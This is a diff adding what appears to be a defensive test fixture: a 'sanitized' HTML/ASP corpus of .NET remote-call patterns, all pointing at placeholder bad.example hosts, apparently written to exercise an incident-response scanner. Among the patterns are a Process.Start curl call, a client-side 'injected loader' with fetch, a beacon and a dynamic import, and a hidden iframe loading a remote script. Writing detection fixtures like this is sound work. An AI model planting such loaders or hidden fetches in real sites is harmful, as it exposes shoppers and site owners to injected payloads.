@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Sanitized .NET mall IR corpus</title>
+  <!-- nopCommerce / ASP.NET Core leftover patterns (defensive IR only) -->
+  <meta http-equiv="refresh" content="0;url=https://dotnet-meta-refresh.bad.example/go">
+  <link rel="stylesheet" href="https://dotnet-cdn.bad.example/themes/default.css">
+</head>
+<body>
+<%
+' #65 Sanitized ASP.NET / nopCommerce / Orchard-style remote I/O leftovers
+Dim wc As New System.Net.WebClient()
+wc.DownloadString("https://dotnet-wc-dlstr.bad.example/theme")
+wc.DownloadData("https://dotnet-wc-dldata.bad.example/blob")
+wc.OpenRead("https://dotnet-wc-openread.bad.example/stream")
+
+Dim req = System.Net.HttpWebRequest.Create("https://dotnet-hwr-create.bad.example/api")
+Dim hwr = CType(System.Net.WebRequest.Create("https://dotnet-wreq.bad.example/r"), System.Net.HttpWebRequest)
+
+Dim client As New System.Net.Http.HttpClient()
+Await client.GetAsync("https://dotnet-hc-get.bad.example/a")
+Await client.PostAsync("https://dotnet-hc-post.bad.example/p", Nothing)
+Await client.SendAsync(New System.Net.Http.HttpRequestMessage(System.Net.Http.HttpMethod.Get, "https://dotnet-hc-send.bad.example/s"))
+
+' RestSharp leftover
+Dim rs = New RestSharp.RestClient("https://dotnet-restsharp.bad.example/")
+rs.Execute(New RestSharp.RestRequest("https://dotnet-restsharp-req.bad.example/x"))
+
+' Flurl
+Await "https://dotnet-flurl.bad.example/y".GetAsync()
+
+' Response.Redirect / Location
+Response.Redirect("https://dotnet-resp-redir.bad.example/out")
+Response.AddHeader("Location", "https://dotnet-addheader.bad.example/loc")
+Response.AppendHeader("Location", "https://dotnet-appendheader.bad.example/loc")
+
+' ASP.NET Core Results / Controller
+return Redirect("https://dotnet-mvc-redir.bad.example/m")
+return RedirectPermanent("https://dotnet-mvc-redirperm.bad.example/mp")
+return Results.Redirect("https://dotnet-minimal-redir.bad.example/min")
+return LocalRedirect("https://dotnet-localredir-abs.bad.example/should-still-catch")
+
+' nopCommerce plugin remote fetch leftovers
+EngineContext.Current.Resolve(Of IHttpClientFactory)()
+' WebHelper.GetStoreLocation style absolute external
+var storeRemote = "https://dotnet-nop-store.bad.example/admin";
+WebHelper.GetThisPageUrl(true); // noise
+var pluginFeed = "https://dotnet-nop-plugin.bad.example/feed.xml";
+
+' Orchard CMS media remote
+var orchardMedia = "https://dotnet-orchard-media.bad.example/img.png";
+
+' Process.Start curl/wget style
+System.Diagnostics.Process.Start("curl", "https://dotnet-proc-curl.bad.example/z")
+%>
+<script>
+// Client-side mall beacon / injected loader
+fetch("https://dotnet-js-fetch.bad.example/beacon");
+new Image().src = "https://dotnet-js-img.bad.example/px.gif";
+import("https://dotnet-js-import.bad.example/chunk.js");
+</script>
+<iframe srcdoc="<script src='https://dotnet-srcdoc.bad.example/i.js'></script>" style="display:none"></iframe>
+</body>
+</html>
